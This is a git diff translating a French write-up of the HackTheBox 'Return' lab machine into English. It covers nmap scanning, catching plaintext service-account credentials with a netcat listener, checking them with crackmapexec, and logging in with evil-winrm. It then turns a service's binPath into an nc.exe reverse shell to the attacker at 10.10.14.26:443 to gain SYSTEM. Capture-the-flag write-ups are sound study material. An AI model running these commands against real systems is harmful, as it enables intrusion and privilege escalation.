@@ -29,26 +29,26 @@ layout:
 
 * Network Printer Abuse
 * Abusing Server Operators Group
-* Service Configuration Manipulation
+* Service Configuration Handling
 {% endhint %}
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2439).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2440).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.108 -oG allPorts
@@ -56,15 +56,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.108 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2441).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard.
+Use the extractPorts function to display open ports in a concise format and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (2442).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p53,80,88,135,139,389,445,464,593,636,3268,5985,9389,47001,49664,49665,49666,49668,49671,49674,49675,49679,49682,4969 10.10.11.108 -oN targeted
@@ -72,7 +72,7 @@ nmap -sCV -p53,80,88,135,139,389,445,464,593,636,3268,5985,9389,47001,49664,4966
 
 <figure><img src="../../../.gitbook/assets/image (2443).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file
 
 <figure><img src="../../../.gitbook/assets/image (2444).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -82,36 +82,36 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 ## Network Printer Abuse
 
-Dans les paramètres du port 80, on découvre une configuration de serveur pointant vers `print.return.local` via le port 389.
+In port 80 settings, a server configuration pointing to `print.return.local` via port 389 is discovered.
 
 <figure><img src="../../../.gitbook/assets/image (2446).png" alt=""><figcaption></figcaption></figure>
 
-**Écoute sur le Port 389**\
-En plaçant `netcat` en écoute sur le port 389
+**Listen to Port 389**\
+By placing `netcat` on the 389 port
 
 ```bash
 nc -nlvp 389
 ```
 
-* Une connexion est reçue, révélant les identifiants d’un utilisateur `svc-printer` avec le mot de passe `1edFg43012!!`.
+* A connection is received, revealing the credentials of a `svc-printer` user with the `1edFg43012!!` password.
 
 <figure><img src="../../../.gitbook/assets/image (2447).png" alt="" width="542"><figcaption></figcaption></figure>
 
-**Vérification des Identifiants avec WinRM**
+**Identifier verification with WinRM**
 
-Le port WinRM (5985) étant ouvert, on vérifie la validité des identifiants avec `crackmapexec` :
+As the WinRM port (5985) is open, the IDs are checked with `crackmapexec`:
 
 ```bash
 crackmapexec winrm 10.10.11.108 -u 'svc-printer' -p '1edFg43012!!'
 ```
 
-* La réponse "pwned" confirme la validité des identifiants.
+* The "pwned" answer confirms the validity of the credentials.
 
 <figure><img src="../../../.gitbook/assets/image (2448).png" alt=""><figcaption></figcaption></figure>
 
-**Connexion via Evil-WinRM**
+**Login via Evil-WinRM**
 
-Utilisation de `evil-winrm` pour obtenir une session shell avec `svc-printer` :
+Using `evil-winrm` to get a shell session with `svc-printer`:
 
 <pre class="language-bash"><code class="lang-bash"><strong>evil-winrm -i 10.10.11.108 -u 'svc-printer' -p '1edFg43012!!'
 </strong></code></pre>
@@ -126,18 +126,18 @@ Utilisation de `evil-winrm` pour obtenir une session shell avec `svc-printer` :
 
 {% embed url="https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation/integrity-levels" %}
 
-**Vérification des Groupes d’Appartenance**\
-La commande `whoami /groups` indique que l’utilisateur appartient au groupe `Mandatory Label\High Mandatory Level`, ce qui lui permet de gérer les services.
+**Audit of the Groups of Members**\
+The `whoami /groups` command indicates that the user belongs to the `Mandatory Label\High Mandatory Level` group, allowing him to manage the services.
 
 <figure><img src="../../../.gitbook/assets/image (2451).png" alt=""><figcaption></figcaption></figure>
 
 **Manipulation de Services pour l'Privilege Escalation**\
-L'utilisateur peut potentiellement modifier un service et le redémarrer pour exécuter une commande avec des privilèges plus élevés.
+The user can potentially modify a service and restart it to execute a command with higher privileges.
 
 <figure><img src="../../../.gitbook/assets/image (1102).png" alt=""><figcaption></figcaption></figure>
 
-**Tentative de Création d'un Service**\
-Une tentative de création d’un service de reverse shell est effectuée avec `sc.exe`, mais sans les droits nécessaires :
+**Creation of a Service**\
+An attempt to create a shell reverse service is made with `sc.exe`, but without the necessary rights:
 
 <pre class="language-powershell"><code class="lang-powershell"><strong>sc.exe create reverse binPath="C:\Users\svc-printer\Desktop\nc.exe -e cmd 10.10.14.26 443"
 </strong></code></pre>
@@ -145,7 +145,7 @@ Une tentative de création d’un service de reverse shell est effectuée avec `
 <figure><img src="../../../.gitbook/assets/image (1105).png" alt=""><figcaption></figcaption></figure>
 
 **Modification du Service VMTools**\
-Pour exploiter un service existant, `nc.exe` est transféré sur la machine cible, puis le service `VMTools` est modifié pour exécuter un reverse shell :
+To operate an existing service, `nc.exe` is transferred to the target machine, then the `VMTools` service is modified to run a shell reverse:
 
 * **Transfert de Netcat**
 
@@ -159,7 +159,7 @@ upload /home/jordan/Desktop/htb/return/content/nc.exe
 
 <figure><img src="../../../.gitbook/assets/image (1104).png" alt=""><figcaption></figcaption></figure>
 
-L'idée ici est de rediriger l'exécutable d'un service pour qu'il exécute une commande de reverse shell, te donnant ainsi potentiellement une session avec des privilèges élevés si le service s'exécute avec des privilèges `SYSTEM`.
+The idea here is to redirect the executable of a service to execute a shell reverse command, giving you potentially a session with high privileges if the service runs with `SYSTEM` privileges.
 
 ```powershell
 sc.exe config VMTools binPath="C:\Users\svc-printer\Desktop\nc.exe -e cmd 10.10.14.26 443"
@@ -167,14 +167,14 @@ sc.exe config VMTools binPath="C:\Users\svc-printer\Desktop\nc.exe -e cmd 10.10.
 
 <figure><img src="../../../.gitbook/assets/image (1107).png" alt=""><figcaption></figcaption></figure>
 
-**Redémarrage du Service**\
-Après configuration, le service est redémarré pour lancer le shell :
+**Restart Service**\
+After configuration, the service is restarted to launch the shell:
 
 <pre class="language-powershell"><code class="lang-powershell">sc.exe stop VMTools
 <strong>sc.exe start VMTools
 </strong></code></pre>
 
-Mise en écoute sur le port 443 pour capter la connexion entrante :
+Listen to port 443 for incoming connection:
 
 ```bash
 sudo rlwrap nc -nlvp 443
